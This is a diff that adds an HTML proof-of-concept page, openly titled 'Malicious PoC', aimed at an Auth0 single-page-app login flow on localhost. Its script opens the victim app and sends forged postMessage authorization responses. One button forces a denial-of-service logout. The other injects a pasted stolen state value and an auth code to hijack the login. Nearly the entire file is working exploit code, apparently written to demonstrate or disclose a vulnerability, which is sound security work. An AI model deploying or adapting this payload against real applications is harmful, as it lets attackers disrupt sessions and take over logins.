@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+    <meta charset="UTF-8" />
+    <title>Malicious PoC – Auth0 SPA JS</title>
+</head>
+
+<body>
+    <h1>Malicious PoC page</h1>
+    <p>This page will open the victim SPA (port 3000) and inject a forged <code>postMessage</code>.</p>
+    <button id="dos">Run DoS (logout)</button>
+    <button id="hijack">Run Success Hijack</button>
+
+    <script>
+        let victimWin;
+
+        function openVictim() {
+            if (!victimWin || victimWin.closed) {
+                victimWin = window.open('http://localhost:3000', '_blank');
+            }
+            return victimWin;
+        }
+
+        function sendMessage(payload) {
+            const win = openVictim();
+            // wait a moment for victim to load
+            setTimeout(() => {
+                try {
+                    win.postMessage(payload, '*');
+                    console.log('payload sent', payload);
+                } catch (e) {
+                    console.error('cannot postMessage', e);
+                }
+            }, 3000);
+        }
+
+        document.getElementById('dos').onclick = () => {
+            sendMessage({
+                type: 'authorization_response',
+                response: {
+                    error: 'login_required',
+                    error_description: 'forged by attacker'
+                }
+            });
+        };
+
+        document.getElementById('hijack').onclick = () => {
+            const state = prompt('Paste stolen state value:');
+            if (!state) return;
+            const code = prompt('Enter an auth code (or fake):', 'FAKE_CODE');
+            sendMessage({
+                type: 'authorization_response',
+                response: { code, state }
+            });
+        };
+    </script>
+</body>
+
+</html>
